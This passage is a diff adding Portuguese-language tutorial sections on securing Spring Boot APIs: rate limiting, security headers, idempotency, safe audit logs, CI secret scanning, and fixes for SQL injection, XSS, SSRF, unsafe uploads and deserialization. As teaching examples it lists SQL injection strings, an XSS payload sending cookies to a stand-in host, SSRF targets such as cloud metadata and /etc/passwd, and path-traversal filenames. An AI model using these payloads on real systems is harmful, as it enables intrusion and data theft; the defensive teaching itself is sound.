+| --- | --- |
+| `Strict` | Nunca enviado em requisição vinda de outro site (quebra links externos logados) |
+| `Lax` | Enviado em navegação de topo por GET; bloqueado em POST de outro site |
+| `None` | Sempre enviado — **exige** `Secure`; só com motivo claro |
+
+#### Decidindo em 30 segundos
+
+```text
+A API usa Authorization: Bearer e não usa cookies?
+   → CSRF pode ficar desabilitado. CORS precisa estar configurado para o front.
+
+A aplicação usa cookie de sessão (ou JWT em cookie)?
+   → CSRF LIGADO + SameSite + HttpOnly + Secure.
+
+O front está em outro domínio e usa cookies?
+   → CORS com allowCredentials=true, origem exata, e CSRF ligado.
+```
+
+---
+
 ### Erros comuns
 
 - Achar que CORS protege a API de acesso externo.
@@ -1772,6 +3599,238 @@ Use o **ID de correlação** (`traceId`, Fase 12) para ligar o erro do cliente a
 - **Actuator protegido** (Fase 4): exponha só `health`/`info` publicamente.
 - **Documentação da API (Swagger)** fora de produção, ou protegida.
 - **Imagens Docker enxutas, executando como usuário não-root.**
+
+### Mais exemplos na prática
+
+#### Rate limit com Bucket4j e Redis
+
+```xml
+<dependency>
+    <groupId>com.bucket4j</groupId>
+    <artifactId>bucket4j-core</artifactId>
+    <version><!-- confira a versão atual --></version>
+</dependency>
+```
+
+```java
+@Component
+class RateLimitFilter extends OncePerRequestFilter {
+
+    private final StringRedisTemplate redis;
+    private static final int LIMITE = 5;
+    private static final Duration JANELA = Duration.ofMinutes(1);
+
+    @Override
+    protected void doFilterInternal(HttpServletRequest req, HttpServletResponse res, FilterChain chain)
+            throws ServletException, IOException {
+
+        String chave = "rl:" + req.getRequestURI() + ":" + ipDe(req) +
+                       ":" + Instant.now().getEpochSecond() / JANELA.toSeconds();
+
+        Long atual = redis.opsForValue().increment(chave);
+        if (atual != null && atual == 1L) redis.expire(chave, JANELA);
+
+        if (atual != null && atual > LIMITE) {
+            res.setStatus(429);
+            res.setHeader("Retry-After", String.valueOf(JANELA.toSeconds()));
+            res.setHeader("X-RateLimit-Limit", String.valueOf(LIMITE));
+            res.setHeader("X-RateLimit-Remaining", "0");
+            res.setContentType(MediaType.APPLICATION_PROBLEM_JSON_VALUE);
+            res.getWriter().write("""
+                {"title":"Muitas tentativas","status":429,"detail":"Aguarde e tente novamente"}""");
+            return;
+        }
+        chain.doFilter(req, res);
+    }
+
+    @Override
+    protected boolean shouldNotFilter(HttpServletRequest req) {
+        return !req.getRequestURI().startsWith("/api/auth/");   // aplica só nas rotas sensíveis
+    }
+
+    private String ipDe(HttpServletRequest req) {
+        // só confie em X-Forwarded-For se VOCÊ controla o proxy que o escreve
+        String xff = req.getHeader("X-Forwarded-For");
+        return (xff != null && CONFIO_NO_PROXY) ? xff.split(",")[0].trim() : req.getRemoteAddr();
+    }
+}
+```
+
+#### Atraso progressivo por conta (melhor que bloquear)
+
+```java
+@Service
+class ControleDeTentativas {
+
+    Duration atrasoPara(int falhas) {
+        return switch (Math.min(falhas, 8)) {
+            case 0, 1, 2 -> Duration.ZERO;
+            case 3 -> Duration.ofSeconds(1);
+            case 4 -> Duration.ofSeconds(3);
+            case 5 -> Duration.ofSeconds(10);
+            case 6 -> Duration.ofSeconds(30);
+            default -> Duration.ofMinutes(5);
+        };
+    }
+}
+```
+
+Bloqueio permanente por conta vira arma: o atacante erra a senha de propósito e tranca o usuário legítimo para fora.
+
+#### Cabeçalhos de segurança, conferidos
+
+```java
+http.headers(h -> h
+    .contentSecurityPolicy(csp -> csp.policyDirectives(
+        "default-src 'none'; frame-ancestors 'none'; base-uri 'none'; form-action 'none'"))
+    .httpStrictTransportSecurity(hsts -> hsts
+        .includeSubDomains(true).maxAgeInSeconds(31536000))
+    .referrerPolicy(r -> r.policy(ReferrerPolicyHeaderWriter.ReferrerPolicy.NO_REFERRER))
+    .frameOptions(FrameOptionsConfig::deny)
+    .permissionsPolicyHeader(p -> p.policy("geolocation=(), camera=(), microphone=()"))
+    .cacheControl(Customizer.withDefaults()));
+```
+
+```bash
+curl -sI https://api.loja.com/api/produtos | grep -iE 'strict|content-security|x-|referrer|permissions'
+```
+
+```text
+strict-transport-security: max-age=31536000 ; includeSubDomains
+content-security-policy: default-src 'none'; frame-ancestors 'none'
+x-content-type-options: nosniff
+x-frame-options: DENY
+referrer-policy: no-referrer
+permissions-policy: geolocation=(), camera=(), microphone=()
+```
+
+#### Limites de tamanho e de carga
+
+```yaml
+server:
+  tomcat:
+    max-http-form-post-size: 1MB
+    max-swallow-size: 2MB
+    connection-timeout: 5s
+    threads.max: 200
+spring:
+  servlet.multipart:
+    max-file-size: 5MB
+    max-request-size: 10MB
+  data.web.pageable:
+    max-page-size: 100
+```
+
+```java
+@GetMapping("/api/produtos")
+Page<ProdutoResumo> listar(@PageableDefault(size = 20) Pageable p) { /* teto garantido acima */ }
+```
+
+#### Idempotência em operações sensíveis
+
+```java
+@PostMapping("/api/pagamentos")
+ResponseEntity<PagamentoDto> pagar(@RequestHeader("Idempotency-Key") @NotBlank String chave,
+                                   @Valid @RequestBody PagamentoRequest req) {
+    return idempotencia.executar(chave, () -> service.pagar(req));
+}
+```
+
+```java
+@Service
+class IdempotenciaService {
+
+    private final StringRedisTemplate redis;
+
+    <T> ResponseEntity<T> executar(String chave, Supplier<T> acao) {
+        String k = "idem:" + chave;
+        Boolean primeiro = redis.opsForValue().setIfAbsent(k, "EM_ANDAMENTO", Duration.ofHours(24));
+        if (!Boolean.TRUE.equals(primeiro)) {
+            String guardado = redis.opsForValue().get(k);
+            if ("EM_ANDAMENTO".equals(guardado)) return ResponseEntity.status(409).build();
+            return ResponseEntity.ok(desserializar(guardado));          // devolve o MESMO resultado
+        }
+        T resultado = acao.get();
+        redis.opsForValue().set(k, serializar(resultado), Duration.ofHours(24));
+        return ResponseEntity.ok(resultado);
+    }
+}
+```
+
+#### Log de auditoria sem vazar dados
+
+```java
+@Service
+class AuditoriaService {
+
+    private static final Logger log = LoggerFactory.getLogger("AUDITORIA");
+
+    void registrar(String acao, Long usuarioId, Map<String, Object> dados) {
+        log.info("acao={} usuario={} correlation={} dados={}",
+            acao, usuarioId, MDC.get("correlationId"), sanitizar(dados));
+    }
+
+    private Map<String, Object> sanitizar(Map<String, Object> dados) {
+        Set<String> proibidos = Set.of("senha", "token", "cartao", "cvv", "authorization");
+        return dados.entrySet().stream().collect(Collectors.toMap(Map.Entry::getKey,
+            e -> proibidos.contains(e.getKey().toLowerCase()) ? "***"
+                 : String.valueOf(e.getValue()).replaceAll("[\\r\\n]", "_")));   // evita log forging
+    }
+}
+```
+
+| Registre | Nunca registre |
+| --- | --- |
+| Login (sucesso e falha), logout | Senha, token, cookie, `Authorization` |
+| Troca de senha, mudança de papel | Cartão, CVV, documento completo |
+| Acesso negado (403) e 429 | Corpo inteiro de requisições sensíveis |
+| Ações administrativas com autor, alvo e horário | Dados pessoais sem necessidade (LGPD) |
+
+#### Segredos e varredura no CI
+
+```yaml
+# .github/workflows/seguranca.yml
+name: seguranca
+on: [push, pull_request]
+jobs:
+  checagens:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with: { fetch-depth: 0 }
+      - name: Varredura de segredos
+        uses: gitleaks/gitleaks-action@v2
+      - uses: actions/setup-java@v4
+        with: { distribution: temurin, java-version: '25' }
+      - name: Dependências vulneráveis
+        run: ./mvnw -B org.owasp:dependency-check-maven:check
+      - name: Testes
+        run: ./mvnw -B verify
+```
+
+```bash
+# rodando localmente antes de commitar
+gitleaks detect --source . --verbose
+./mvnw org.owasp:dependency-check-maven:check
+```
+
+#### Checklist de produção
+
+```text
+[ ] HTTPS obrigatório, HSTS ligado, redirecionamento de HTTP
+[ ] Cabeçalhos de segurança conferidos com curl -I
+[ ] Rate limit em login, cadastro e recuperação de senha
+[ ] Paginação com teto e limites de upload
+[ ] Erros sem stack trace, com id de correlação no log
+[ ] Segredos em cofre/variáveis; secret scanning no CI
+[ ] Actuator e Swagger protegidos ou desligados
+[ ] Dependências atualizadas (Dependabot/Renovate)
+[ ] Usuário do banco sem privilégios administrativos
+[ ] Container sem root, imagem enxuta e atualizada
+[ ] Logs de auditoria com quem, o quê, quando — e sem dado sensível
+```
+
+---
 
 ### Erros comuns
 
@@ -1947,6 +4006,221 @@ Pense como atacante **antes** de codar. Para cada fluxo, pergunte pelas seis ame
 | **gitleaks / trufflehog** | Segredos no repositório |
 
 Pratique **apenas** em ambientes seus ou criados para isso. Atacar sistemas de terceiros sem autorização é crime.
+
+### Mais exemplos na prática
+
+#### Injeção de SQL, do ataque à correção
+
+```java
+// VULNERÁVEL
+@Query(value = "select * from usuario where email = '" + "#{#email}" + "'", nativeQuery = true)
+List<Usuario> buscar(String email);
+
+String sql = "select * from produto where nome like '%" + termo + "%'";
+jdbcTemplate.queryForList(sql);
+```
+
+```text
+termo = ' union select senha_hash, email, null, null from usuario --
+termo = '; drop table pedido; --
+email = ' or '1'='1
+```
+
+```java
+// SEGURO: parâmetros (o banco nunca interpreta o valor como comando)
+jdbc.sql("select id, nome from produto where nome like :termo")
+    .param("termo", "%" + termo + "%")
+    .query(Produto.class).list();
+
+@Query("select u from Usuario u where lower(u.email) = lower(:email)")
+Optional<Usuario> buscar(@Param("email") String email);
+```
+
+```java
+// o que parâmetros NÃO resolvem: nome de coluna e direção de ordenação
+private static final Set<String> ORDENAVEIS = Set.of("nome", "preco", "criadoEm");
+
+Sort ordenacaoSegura(String campo, String direcao) {
+    if (!ORDENAVEIS.contains(campo)) throw new IllegalArgumentException("campo inválido");
+    Sort.Direction d = "desc".equalsIgnoreCase(direcao) ? Sort.Direction.DESC : Sort.Direction.ASC;
+    return Sort.by(d, campo);
+}
+```
+
+#### XSS: o que o back-end pode fazer
+
+```java
+// API JSON: devolva JSON de verdade, não HTML
+@GetMapping(value = "/api/comentarios", produces = MediaType.APPLICATION_JSON_VALUE)
+List<ComentarioDto> listar() { /* … */ }
+```
+
+```java
+// se precisa ACEITAR HTML (editor de texto rico), sanitize na entrada
+// dependência: org.owasp.html:owasp-java-html-sanitizer
+private static final PolicyFactory POLITICA = Sanitizers.FORMATTING
+    .and(Sanitizers.LINKS).and(Sanitizers.BLOCKS);
+
+String limpar(String htmlDoUsuario) { return POLITICA.sanitize(htmlDoUsuario); }
+```
+
+```text
+Entrada: <p onclick="roubar()">Oi <script>fetch('//mal.com?c='+document.cookie)</script></p>
+Saída:   <p>Oi </p>
+```
+
+```java
+// CSP restritiva na API (tópico 10) e cookies HttpOnly completam a defesa
+http.headers(h -> h.contentSecurityPolicy(c -> c.policyDirectives("default-src 'none'")));
+```
+
+#### SSRF: validando URLs informadas pelo usuário
+
+```java
+@Service
+class BuscadorDeImagem {
+
+    private static final Set<String> HOSTS = Set.of("cdn.loja.com", "images.parceiro.com");
+
+    byte[] baixar(String urlInformada) {
+        URI uri = URI.create(urlInformada);
+        validar(uri);
+        return RestClient.create().get().uri(uri)
+            .retrieve().body(byte[].class);
+    }
+
+    private void validar(URI uri) {
+        if (!"https".equals(uri.getScheme())) throw new EntradaInvalida("apenas https");
+        if (!HOSTS.contains(uri.getHost()))   throw new EntradaInvalida("host não permitido");
+        try {
+            for (InetAddress ip : InetAddress.getAllByName(uri.getHost())) {
+                if (ip.isLoopbackAddress() || ip.isAnyLocalAddress()
+                    || ip.isSiteLocalAddress() || ip.isLinkLocalAddress()) {
+                    throw new EntradaInvalida("destino interno");     // bloqueia 127.x, 10.x, 169.254.x
+                }
+            }
+        } catch (UnknownHostException e) { throw new EntradaInvalida("host inválido"); }
+    }
+}
+```
+
+```text
+Alvos clássicos de SSRF:
+http://169.254.169.254/latest/meta-data/        credenciais da nuvem
+http://localhost:8080/actuator/env              configuração interna
+http://10.0.0.5:5432/                           banco na rede privada
+file:///etc/passwd                              arquivo local
+```
+
+Também desative redirecionamentos automáticos (ou revalide a cada salto) e aplique timeout.
+
+#### Upload de arquivos
+
+```java
+@PostMapping(value = "/api/arquivos", consumes = MediaType.MULTIPART_FORM_DATA_VALUE)
+ArquivoDto enviar(@RequestPart MultipartFile arquivo) throws IOException {
+
+    if (arquivo.isEmpty() || arquivo.getSize() > 5 * 1024 * 1024) throw new EntradaInvalida("tamanho");
+
+    // 1) valide o conteúdo REAL, não a extensão nem o content-type enviado
+    String tipo = new Tika().detect(arquivo.getInputStream());
+    if (!Set.of("image/png", "image/jpeg", "application/pdf").contains(tipo)) {
+        throw new EntradaInvalida("tipo não permitido: " + tipo);
+    }
+
+    // 2) gere o nome você mesmo; nunca use o nome enviado
+    String nome = UUID.randomUUID() + extensaoDe(tipo);
+
+    // 3) grave fora do diretório servido, conferindo o caminho final
+    Path destino = pastaBase.resolve(nome).normalize();
+    if (!destino.startsWith(pastaBase)) throw new SecurityException("caminho inválido");
+
+    arquivo.transferTo(destino);
+    return new ArquivoDto(nome, tipo, arquivo.getSize());
+}
+```
+
+```text
+Nomes de arquivo maliciosos:
+../../../../etc/cron.d/backdoor
+..\..\windows\system32\drivers\etc\hosts
+shell.jsp%00.png
+```
+
+#### Desserialização e tipagem polimórfica
+
+```java
+// PERIGOSO: permite ao atacante escolher a classe a ser instanciada
+mapper.activateDefaultTyping(LaissezFaireSubTypeValidator.instance, DefaultTyping.NON_FINAL);
+
+// SEGURO: tipos fechados e declarados
+@JsonTypeInfo(use = JsonTypeInfo.Id.NAME, property = "tipo")
+@JsonSubTypes({
+    @JsonSubTypes.Type(value = PagamentoPix.class,    name = "PIX"),
+    @JsonSubTypes.Type(value = PagamentoCartao.class, name = "CARTAO")
+})
+sealed interface PagamentoRequest permits PagamentoPix, PagamentoCartao {}
+```
+
+Nunca use `ObjectInputStream` com dados vindos de fora.
+
+#### Verificando dependências e imagem
+
+```bash
+./mvnw org.owasp:dependency-check-maven:check          # relatório em target/dependency-check-report.html
+./mvnw versions:display-dependency-updates
+trivy image loja:1.0                                   # vulnerabilidades da imagem Docker
+docker scout cves loja:1.0
+```
+
+```yaml
+# .github/dependabot.yml
+version: 2
+updates:
+  - package-ecosystem: maven
+    directory: "/"
+    schedule: { interval: weekly }
+    open-pull-requests-limit: 5
+  - package-ecosystem: docker
+    directory: "/"
+    schedule: { interval: weekly }
+```
+
+#### Praticando com aplicações vulneráveis
+
+```bash
+docker run --rm -p 3000:3000 bkimminich/juice-shop          # OWASP Juice Shop
+docker run --rm -p 8080:8080 webgoat/webgoat                # OWASP WebGoat (Java/Spring)
+docker run --rm -t ghcr.io/zaproxy/zaproxy zap-baseline.py -t http://host.docker.internal:8080
+```
+
+Use **somente** em ambientes seus. Testar sistemas de terceiros sem autorização é crime.
+
+#### STRIDE aplicado ao login desta fase
+
+| Ameaça | No fluxo de login | Defesa adotada |
+| --- | --- | --- |
+| **S**poofing | Fingir ser outro usuário | Senha com BCrypt, MFA, token assinado |
+| **T**ampering | Alterar o papel dentro do JWT | Assinatura verificada; algoritmo fixo |
+| **R**epudiation | "Não fui eu que cancelei" | Log de auditoria com autor, ação e horário |
+| **I**nformation disclosure | Descobrir quem tem conta | Mensagens uniformes; erros sem detalhe |
+| **D**enial of service | Força bruta e flood no login | Rate limit, atraso progressivo, timeouts |
+| **E**levation of privilege | Virar admin pelo cadastro | DTO fechado; papel definido no servidor |
+
+#### Revisão final, em forma de perguntas
+
+```text
+1. Toda rota que altera estado exige autenticação E autorização?
+2. Todo acesso a um objeto por id verifica o DONO, não só o papel?
+3. Alguma consulta concatena string vinda do usuário?
+4. Algum erro devolve stack trace, SQL ou nome de classe?
+5. Existe limite de tentativas no login e nas rotas caras?
+6. Todos os segredos estão fora do repositório?
+7. As dependências foram atualizadas no último mês?
+8. Existe teste automatizado que PROVA cada negativa (401, 403, 404)?
+```
+
+---
 
 ### Erros comuns
 
